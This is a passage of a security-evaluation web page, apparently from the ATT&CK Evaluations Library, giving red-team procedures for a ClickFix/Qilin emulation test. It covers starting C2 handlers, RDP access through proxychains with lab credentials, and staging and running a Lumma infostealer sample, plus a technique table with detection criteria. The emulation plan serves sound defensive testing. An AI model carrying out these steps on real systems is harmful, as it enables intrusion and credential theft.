@@ -1,0 +1,776 @@
+<!DOCTYPE html>
+<html lang="en" class="h-full">
+<head>
+    <script async src="https://www.googletagmanager.com/gtag/js?id=G-ST8G6EL3M2"></script>
+    <script data-cfasync="false">window.dataLayer = window.dataLayer || [];function gtag(){dataLayer.push(arguments);}gtag('js', new Date());gtag('config', 'G-ST8G6EL3M2');</script>
+
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width,initial-scale=1">
+    <meta name="color-scheme" content="light dark">
+    <meta name="turbo-root" content="/ael">
+    <meta name="turbo-cache-control" content="no-cache" data-turbo-track="reload" data-track-token="4.6.0.850146104165">
+
+    <!-- See retype.com -->
+    <meta name="generator" content="Retype 4.6.0">
+
+    <!-- Primary Meta Tags -->
+    <title>Protections Test 2 Scenario</title>
+    <meta name="title" content="Protections Test 2 Scenario">
+    <meta name="description" content="☣️ Initiate an RDP session to the Kali attack host trex (75.2.0.70) if one does not already exist.">
+
+    <!-- Canonical -->
+    <link rel="canonical" href="https://attackevals.github.io/ael/enterprise/clickfix_qilin/emulation_plan/protections_test_2_scenario/">
+    <link rel="sitemap" type="application/xml" title="Sitemap" href="https://attackevals.github.io/ael/sitemap.xml">
+
+    <!-- Open Graph -->
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="https://attackevals.github.io/ael/enterprise/clickfix_qilin/emulation_plan/protections_test_2_scenario/">
+    <meta property="og:title" content="Protections Test 2 Scenario">
+    <meta property="og:description" content="☣️ Initiate an RDP session to the Kali attack host trex (75.2.0.70) if one does not already exist.">
+    <meta property="og:site_name" content="ATTACK Evaluation Library">
+    <meta property="og:locale" content="en_US">
+
+    <!-- Twitter -->
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:url" content="https://attackevals.github.io/ael/enterprise/clickfix_qilin/emulation_plan/protections_test_2_scenario/">
+    <meta name="twitter:title" content="Protections Test 2 Scenario">
+    <meta name="twitter:description" content="☣️ Initiate an RDP session to the Kali attack host trex (75.2.0.70) if one does not already exist.">
+
+    <!-- Alternate Markdown -->
+    <link rel="alternate" type="text/markdown" href="https://attackevals.github.io/ael/enterprise/clickfix_qilin/emulation_plan/protections_test_2_scenario.md">
+
+    <script data-cfasync="false">(function(){var cl=document.documentElement.classList,ls=localStorage.getItem("retype_scheme"),hd=cl.contains("dark"),hl=cl.contains("light"),wm=window.matchMedia&&window.matchMedia("(prefers-color-scheme: dark)").matches;if(ls==="dark"||(!ls&&wm&&!hd&&!hl)){cl.remove("light");cl.add("dark")}else if(ls==="light"||(!ls&&!wm&&!hd&&!hl)){cl.remove("dark");cl.add("light")}})();</script>
+
+    <link id="retype-favicon" rel="icon" href="../../../../favicon.png" />
+    <link href="../../../../resources/css/retype.css?v=4.6.0.850146104165" rel="stylesheet">
+
+    <script data-cfasync="false" src="../../../../resources/js/config.js?v=4.6.0.850146104165" data-turbo-eval="false" defer></script>
+    <script data-cfasync="false" src="../../../../resources/js/retype.js?v=4.6.0" data-turbo-eval="false" defer></script>
+    <script id="lunr-js" data-cfasync="false" src="../../../../resources/js/lunr.js?v=4.6.0.850146104165" data-turbo-eval="false" defer></script>
+    <script id="prism-js" data-cfasync="false" src="../../../../resources/js/prism.js?v=4.6.0.850146104165" defer></script>
+</head>
+<body>
+    <div id="retype-app" class="relative text-base antialiased text-base-text bg-base-bg font-body">
+    <div class="absolute bottom-0 left-0" style="top: 5rem; right: 50%"></div>
+
+    <header id="retype-header" class="sticky top-0 z-30 flex w-full h-16 bg-header-bg border-b border-header-border md:h-20">
+        <div class="container relative flex items-center justify-between pr-6 grow md:justify-start">
+            <!-- Mobile menu button skeleton -->
+            <button v-cloak class="skeleton retype-mobile-menu-button flex items-center justify-center shrink-0 overflow-hidden dark:text-white focus:outline-hidden rounded-full w-10 h-10 ml-3.5 md:hidden"><svg xmlns="http://www.w3.org/2000/svg" class="mb-px shrink-0" width="24" height="24" viewBox="0 0 24 24" role="presentation" style="margin-bottom: 0px;"><g fill="currentColor"><path d="M2 4h20v2H2zM2 11h20v2H2zM2 18h20v2H2z"></path></g></svg></button>
+            <div v-cloak id="retype-sidebar-left-toggle-button"></div>
+    
+            <!-- Logo -->
+            <div class="flex items-center justify-between h-full py-2 md:w-75">
+                <div class="flex items-center px-2 md:px-6">
+                    <a id="retype-branding-logo" href="https://attackevals.github.io/ael/" class="flex items-center leading-snug text-xl">
+                        <span class="w-10 mr-2 grow-0 shrink-0 overflow-hidden">
+                            <img class="max-h-10 md:inline-block" src="../../../../images/attackevals-logo.png" alt="" width="40" height="40">
+                        </span>
+                        <span class="dark:text-white font-bold line-clamp-1 md:line-clamp-2">ATTACK Evaluation Library</span>
+                    </a>
+                </div>
+    
+                <span class="hidden h-8 border-r md:inline-block border-base-border"></span>
+            </div>
+    
+            <div class="flex justify-between md:grow">
+                <!-- Top Nav -->
+                <nav id="retype-header-nav" class="hidden md:flex">
+                    <ul class="flex flex-col mb-4 md:pl-16 md:mb-0 md:flex-row md:items-center">
+                        <li class="mr-6">
+                            <a class="py-2 md:mb-0 inline-flex items-center text-sm whitespace-nowrap transition-colors duration-200 ease-linear md:text-header-text font-header-text hover:text-header-text-hover" href="https://attackevals.mitre-engenuity.org">Attack Evaluations</a>
+                        </li>
+    
+                    </ul>
+                </nav>
+    
+                <div v-cloak class="flex justify-end grow">
+                    <div id="retype-mobile-search-button"></div>
+                    <doc-search-desktop></doc-search-desktop>
+    
+                    <doc-theme-switch class="lg:ml-2"></doc-theme-switch>
+                    <doc-history></doc-history>
+                </div>
+            </div>
+        </div>
+    </header>
+
+
+    <div id="retype-container" class="container relative flex bg-white">
+        <!-- Sidebar Skeleton -->
+        <div v-cloak class="fixed flex flex-col shrink-0 duration-300 ease-in-out bg-sidebar-left-bg border-sidebar-left-border sidebar top-20 w-75 border-r h-screen md:sticky transition-transform skeleton">
+        
+            <div class="flex items-center h-16 px-6">
+                <input id="retype-filter-input-mock" class="w-full h-10 pl-8 px-3 py-2 transition-colors duration-200 ease-linear bg-filter-bg border border-filter-border rounded-lg shadow-none md:text-sm hover:border-filter-border-hover focus:outline-hidden focus:border-filter-border-focus placeholder-filter-placeholder" type="text">
+            </div>
+        
+            <div class="pl-6 mt-1 mb-4">
+                <div class="w-32 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+                <div class="w-48 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+                <div class="w-40 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+                <div class="w-32 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+                <div class="w-48 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+                <div class="w-40 h-3 mb-4 bg-skeleton-bg rounded-full loading"></div>
+            </div>
+        
+        </div>
+        
+        <!-- Sidebar component -->
+        <doc-sidebar v-cloak>
+            <template #sidebar-footer>
+                <div class="shrink-0 mt-auto border-t md:bg-transparent md:border-none dark:border-base-border">
+        
+                    <div class="py-3 px-6 md:hidden border-b dark:border-base-border">
+                        <nav>
+                            <ul class="flex flex-wrap justify-center items-center">
+                                <li class="mr-6">
+                                    <a class="block py-1 inline-flex items-center text-sm whitespace-nowrap transition-colors duration-200 ease-linear md:text-header-text font-header-text hover:text-header-text-hover" href="https://attackevals.mitre-engenuity.org">Attack Evaluations</a>
+                                </li>
+        
+                            </ul>
+                        </nav>
+                    </div>
+                </div>
+            </template>
+        </doc-sidebar>
+
+        <div class="grow min-w-0 bg-body-bg">
+            <!-- Render "toolbar" template here on api pages --><!-- Render page content -->
+<div class="flex">
+    <div id="retype-main" class="min-w-0 p-4 grow md:px-16">
+        <main class="relative pb-12 lg:pt-2">
+            <div class="relative retype-markdown" id="retype-content">
+                <!-- Rendered if sidebar right is enabled -->
+                <div id="retype-sidebar-right-toggle"></div>
+                <nav id="retype-breadcrumb" class="breadcrumb" aria-label="Breadcrumb">
+                    <ol role="list">
+                        <li class="pr-4">
+                            <a href="../../../../" class="pr-4">
+                                ATT&amp;​CK Evaluations Library
+                            </a>
+                            <svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" width="18" height="18" viewBox="0 0 24 24" aria-hidden="true">
+                                <path d="M8.72 18.78a.75.75 0 0 1 0-1.06L14.44 12 8.72 6.28a.751.751 0 0 1 .018-1.042.751.751 0 0 1 1.042-.018l6.25 6.25a.75.75 0 0 1 0 1.06l-6.25 6.25a.75.75 0 0 1-1.06 0Z"/>
+                            </svg>
+                        </li>
+                        <li class="pr-4">
+                            <span class="pr-4">
+                                Enterprise
+                            </span>
+                            <svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" width="18" height="18" viewBox="0 0 24 24" aria-hidden="true">
+                                <path d="M8.72 18.78a.75.75 0 0 1 0-1.06L14.44 12 8.72 6.28a.751.751 0 0 1 .018-1.042.751.751 0 0 1 1.042-.018l6.25 6.25a.75.75 0 0 1 0 1.06l-6.25 6.25a.75.75 0 0 1-1.06 0Z"/>
+                            </svg>
+                        </li>
+                        <li class="pr-4">
+                            <a href="../../../../enterprise/clickfix_qilin/" class="pr-4">
+                                Click​Fix/Qilin
+                            </a>
+                            <svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" width="18" height="18" viewBox="0 0 24 24" aria-hidden="true">
+                                <path d="M8.72 18.78a.75.75 0 0 1 0-1.06L14.44 12 8.72 6.28a.751.751 0 0 1 .018-1.042.751.751 0 0 1 1.042-.018l6.25 6.25a.75.75 0 0 1 0 1.06l-6.25 6.25a.75.75 0 0 1-1.06 0Z"/>
+                            </svg>
+                        </li>
+                        <li class="pr-4">
+                            <a href="../../../../enterprise/clickfix_qilin/emulation_plan/" class="pr-4">
+                                Click​Fix/Qilin Emulation Plans
+                            </a>
+                            <svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" width="18" height="18" viewBox="0 0 24 24" aria-hidden="true">
+                                <path d="M8.72 18.78a.75.75 0 0 1 0-1.06L14.44 12 8.72 6.28a.751.751 0 0 1 .018-1.042.751.751 0 0 1 1.042-.018l6.25 6.25a.75.75 0 0 1 0 1.06l-6.25 6.25a.75.75 0 0 1-1.06 0Z"/>
+                            </svg>
+                        </li>
+                        <li class="pr-4">
+                            <a href="../../../../enterprise/clickfix_qilin/emulation_plan/protections_test_2_scenario/" class="pr-4">
+                                Protections Test 2 Scenario
+                            </a>
+                        </li>
+                    </ol>
+                </nav>
+
+                <doc-page-actions></doc-page-actions>
+
+                <!-- Page content  -->
+<h1 id="protections-test-2-scenario">Protections Test 2 Scenario</h1>
+<h2 id="setup">Setup</h2>
+<h3 id="procedures">Procedures</h3>
+<ul>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Initiate an RDP session to the Kali attack host <code translate="no" v-pre>trex (75.2.0.70)</code> if one
+does not already exist.</p>
+<retype-table copy-text="| Destination | Username | Password
+  |  - | - | -
+  | 75.2.0.70 | op1 | Atrocious-Cathedral">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Destination</th>
+<th>Username</th>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>75.2.0.70</td>
+<td>op1</td>
+<td>Atrocious-Cathedral</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> If the C2 server is not currently running, open a new bash terminal and run
+the following commands to start the simple file server and Lumma handlers.</p>
+<retype-table copy-text="| Password
+  |  -
+  | Atrocious-Cathedral">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Atrocious-Cathedral</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">cd /opt/kalidev/clickfix_qilin/Resources/controlServer
+sudo ./controlServer -c config/protections.yml</code></pre>
+</doc-codeblock></div>
+<ul>
+<li>
+<p><em><strong>Expected Output</strong></em></p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-none"><code v-pre class="language-none">...
+   [INFO] 2026/07/07 13:06:54 Starting C2 handlers
+   [INFO] 2026/07/07 13:06:54 [CLICKFIX] Starting clickfix Handler to listen on 75.2.0.70:8001
+   [INFO] 2026/07/07 13:06:54 [CLICKFIX] Configured to use HTTP
+[SUCCESS] 2026/07/07 13:06:54 Started handler clickfix
+   [INFO] 2026/07/07 13:06:54 [LUMMA] Starting lumma Handler to listen on 75.2.0.70:8003
+   [INFO] 2026/07/07 13:06:54 [LUMMA] Configured to use HTTPS
+   [INFO] 2026/07/07 13:06:54 [LUMMA] lumma HTTPS cert: config/limu_prot.pem.
+   [INFO] 2026/07/07 13:06:54 [LUMMA] lumma HTTPS key: config/limu_prot.key
+[SUCCESS] 2026/07/07 13:06:54 Started handler lumma
+   [INFO] 2026/07/07 13:06:54 [Simple File Server] Serving files from /opt/kalidev/clickfix_qilin/Resources/payloads at URL prefix /files
+   [INFO] 2026/07/07 13:06:54 [Simple File Server] Starting Simple File Server on endpoint 75.2.0.70:8002
+   [INFO] 2026/07/07 13:06:54 Configured Simple File Server to use HTTPS
+   [INFO] 2026/07/07 13:06:54 [Simple File Server] simplefileserver HTTPS cert: config/sfs_prot.pem.
+   [INFO] 2026/07/07 13:06:54 [Simple File Server] simplefileserver HTTPS key: config/sfs_prot.key
+[SUCCESS] 2026/07/07 13:06:54 Started handler simplefileserver
+   [INFO] 2026/07/07 13:06:54 [BRICKSTORM] Starting brickstorm Handler to listen on 75.2.0.70:8005
+   [INFO] 2026/07/07 13:06:54 [BRICKSTORM] Configured to use HTTPS / WSS
+   [INFO] 2026/07/07 13:06:54 [BRICKSTORM] brickstorm HTTPS cert: config/indo_prot.pem.
+   [INFO] 2026/07/07 13:06:54 [BRICKSTORM] brickstorm HTTPS key: config/indo_prot.key
+[SUCCESS] 2026/07/07 13:06:54 Started handler brickstorm
+   [INFO] 2026/07/07 13:06:54 Initializing REST API server without database
+   [INFO] 2026/07/07 13:06:54 Waiting for connections</code></pre>
+</doc-codeblock></div>
+</li>
+</ul>
+</li>
+</ul>
+<h2 id="step-1---initial-access">Step 1 - Initial Access</h2>
+<h3 id="voice-track">Voice Track</h3>
+<p>The adversary RDPs into the victim workstation from attacker-controlled
+infrastructure (through a proxy) using previously obtained credentials
+(white-carded). Once on the victim workstation, the adversary transfers the
+Lumma infostealer over the RDP connection and executes it. The infostealer
+performs anti-sandbox checks before proceeding with its activity. (Note: initial
+access skips SSO and Guacamole to keep this test Windows-only)</p>
+<h3 id="procedures-1">Procedures</h3>
+<ul>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> In Kali, open a new bash terminal and run the following commands to stage the
+payload in a separate local directory and connect to the victim workstation over
+xfreerdp through proxychains.</p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">mkdir /tmp/test2;
+cp /opt/kalidev/clickfix_qilin/Resources/payloads/limusaurus_evolved.exe /tmp/test2;
+proxychains4 -f /etc/proxy-prot-test-2.conf xfreerdp +clipboard /u:islasorna\\asidhu /p:&quot;Tidepool-Starling&quot; /v:10.23.4.102 /drive:X,/tmp/test2</code></pre>
+</doc-codeblock></div>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> In the xfreerdp session to the domain workstation <code translate="no" v-pre>spino (10.23.4.102)</code>, open
+file explorer, go to <code translate="no" v-pre>This PC</code> on the left-hand side, then navigate to <code translate="no" v-pre>X on trex</code>. Drag <code translate="no" v-pre>limusaurus_evolved.exe</code> to the desktop to copy it there.</p>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Double click <code translate="no" v-pre>limusaurus_evolved.exe</code> on the user&#x27;s desktop to execute it.</p>
+</li>
+<li>
+<p><span class="docs-emoji">&#x1F551;</span> Record the timestamp</p>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Move the mouse in slow, smooth movements for multiple seconds at a time, and
+periodically switch to the Kali C2 server to check for a Lumma infostealer
+connection. If no connection appears, move the mouse on the victim workstation
+again for several seconds and check again in order for the infostealer to move
+past its anti-sandbox checks</p>
+</li>
+<li>
+<p><span class="docs-emoji">&#x1F4F8;</span> Screenshot the following items:</p>
+<ul>
+<li><span class="docs-emoji">&#x1F4D5;</span> Adversary output</li>
+</ul>
+</li>
+<li>
+<p><span class="docs-emoji">&#x1F551;</span> Record the timestamp</p>
+</li>
+</ul>
+<h3 id="reference-tables">Reference Tables</h3>
+<retype-table copy-text="| Tactic | Technique ID | Technique Name | Platform | Detection Criteria | Category | Stage | Red Team Activity | Hosts | Users | Source Code Links | Relevant CTI Reports
+|  - | - | - | - | - | - | - | - | - | - | - | -
+| Initial Access | T1078.002 | Valid Accounts: Domain Accounts | Windows | `asidhu` logs into `spino (10.23.4.102)` | Critical | Early | Adversary logs into victim workstation as `asidhu` | spino (10.23.4.102) | asidhu | - | -
+| Initial Access | T1021.001 | Remote Services: Remote Desktop Protocol | Windows | `asidhu` logs into `spino (10.23.4.102)` over RDP | Critical | Early | Adversary RDPs into victim workstation as `asidhu` | spino (10.23.4.102) | asidhu | - | -
+| Command and Control | T1105 | Ingress Tool Transfer | Windows | `limusaurus_evolved.exe` is copied from `\\tsclient\X\limusaurus_evolved.exe` to `C:\Users\asidhu\Desktop\limusaurus_evolved.exe` | High | Early | Adversary ingresses `limusaurus_evolved.exe` to victim user workstation. | spino (10.23.4.102) | asidhu | - | -
+| Defense Evasion | T1027.007 | Obfuscated Files or Information: Dynamic API Resolution | Windows | `limusaurus_evolved.exe` dynamically resolves API functions. | Medium | Early | Lumma dynamically resolves API functions | spino (10.23.4.102) | asidhu | [functions.cpp](../Resources/lumma/stealer/src/functions.cpp) | [4], [5]
+| Defense Evasion | T1106 | Native API | Windows | `limusaurus_evolved.exe` uses Heaven's gate to execute API calls in 64-bit mode from a 32-bit process | Medium | Early | Lumma uses Heaven's gate to execute API calls in 64-bit mode from a 32-bit process | spino (10.23.4.102) | asidhu | [gatekeeper](../Resources/lumma/shellcode/src/gatekeeper), [FetchFunctions](../Resources/lumma/stealer/src/functions.cpp#L122-L193), [ZwWriteFile example invocation](../Resources/lumma/stealer/src/util.cpp#L18-L28) | [2], [4], [5]
+| Defense Evasion | T1622 | Debugger Evasion | Windows | `limusaurus_evolved.exe` uses Heaven's gate to execute API calls in 64-bit mode from a 32-bit process | Medium | Early | Lumma uses Heaven's gate to execute API calls in 64-bit mode from a 32-bit process | spino (10.23.4.102) | asidhu | [gatekeeper](../Resources/lumma/shellcode/src/gatekeeper), [FetchFunctions](../Resources/lumma/stealer/src/functions.cpp#L122-L193), [ZwWriteFile example invocation](../Resources/lumma/stealer/src/util.cpp#L18-L28) | [2], [4], [5]">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Tactic</th>
+<th>Technique ID</th>
+<th>Technique Name</th>
+<th>Platform</th>
+<th>Detection Criteria</th>
+<th>Category</th>
+<th>Stage</th>
+<th>Red Team Activity</th>
+<th>Hosts</th>
+<th>Users</th>
+<th>Source Code Links</th>
+<th>Relevant CTI Reports</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Initial Access</td>
+<td>T1078.002</td>
+<td>Valid Accounts: Domain Accounts</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>asidhu</code> logs into <code translate="no" v-pre>spino (10.23.4.102)</code></td>
+<td>Critical</td>
+<td>Early</td>
+<td>Adversary logs into victim workstation as <code translate="no" v-pre>asidhu</code></td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td>-</td>
+<td>-</td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>T1021.001</td>
+<td>Remote Services: Remote Desktop Protocol</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>asidhu</code> logs into <code translate="no" v-pre>spino (10.23.4.102)</code> over RDP</td>
+<td>Critical</td>
+<td>Early</td>
+<td>Adversary RDPs into victim workstation as <code translate="no" v-pre>asidhu</code></td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td>-</td>
+<td>-</td>
+</tr>
+<tr>
+<td>Command and Control</td>
+<td>T1105</td>
+<td>Ingress Tool Transfer</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> is copied from <code translate="no" v-pre>\\tsclient\X\limusaurus_evolved.exe</code> to <code translate="no" v-pre>C:\Users\asidhu\Desktop\limusaurus_evolved.exe</code></td>
+<td>High</td>
+<td>Early</td>
+<td>Adversary ingresses <code translate="no" v-pre>limusaurus_evolved.exe</code> to victim user workstation.</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td>-</td>
+<td>-</td>
+</tr>
+<tr>
+<td>Defense Evasion</td>
+<td>T1027.007</td>
+<td>Obfuscated Files or Information: Dynamic API Resolution</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> dynamically resolves API functions.</td>
+<td>Medium</td>
+<td>Early</td>
+<td>Lumma dynamically resolves API functions</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td><a href="../../resources/lumma/stealer/src/functions.cpp">functions.cpp</a></td>
+<td><a href="https://securityscorecard.com/wp-content/uploads/2024/01/Whitepaper-Revisiting-Heavens-Gate-With-Lumma-Stealer.pdf" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.trellix.com/blogs/research/a-deep-dive-into-the-latest-version-of-lumma-infostealer/" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Defense Evasion</td>
+<td>T1106</td>
+<td>Native API</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> uses Heaven&#x27;s gate to execute API calls in 64-bit mode from a 32-bit process</td>
+<td>Medium</td>
+<td>Early</td>
+<td>Lumma uses Heaven&#x27;s gate to execute API calls in 64-bit mode from a 32-bit process</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td><a href="../resources/lumma/shellcode/src/gatekeeper">gatekeeper</a>, <a href="../../resources/lumma/stealer/src/functions.cpp#L122-L193">FetchFunctions</a>, <a href="../../resources/lumma/stealer/src/util.cpp#L18-L28">ZwWriteFile example invocation</a></td>
+<td><a href="https://www.microsoft.com/en-us/security/blog/2025/05/21/lumma-stealer-breaking-down-the-delivery-techniques-and-capabilities-of-a-prolific-infostealer/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://securityscorecard.com/wp-content/uploads/2024/01/Whitepaper-Revisiting-Heavens-Gate-With-Lumma-Stealer.pdf" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.trellix.com/blogs/research/a-deep-dive-into-the-latest-version-of-lumma-infostealer/" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Defense Evasion</td>
+<td>T1622</td>
+<td>Debugger Evasion</td>
+<td>Windows</td>
+<td><code translate="no" v-pre>limusaurus_evolved.exe</code> uses Heaven&#x27;s gate to execute API calls in 64-bit mode from a 32-bit process</td>
+<td>Medium</td>
+<td>Early</td>
+<td>Lumma uses Heaven&#x27;s gate to execute API calls in 64-bit mode from a 32-bit process</td>
+<td>spino (10.23.4.102)</td>
+<td>asidhu</td>
+<td><a href="../resources/lumma/shellcode/src/gatekeeper">gatekeeper</a>, <a href="../../resources/lumma/stealer/src/functions.cpp#L122-L193">FetchFunctions</a>, <a href="../../resources/lumma/stealer/src/util.cpp#L18-L28">ZwWriteFile example invocation</a></td>
+<td><a href="https://www.microsoft.com/en-us/security/blog/2025/05/21/lumma-stealer-breaking-down-the-delivery-techniques-and-capabilities-of-a-prolific-infostealer/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://securityscorecard.com/wp-content/uploads/2024/01/Whitepaper-Revisiting-Heavens-Gate-With-Lumma-Stealer.pdf" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 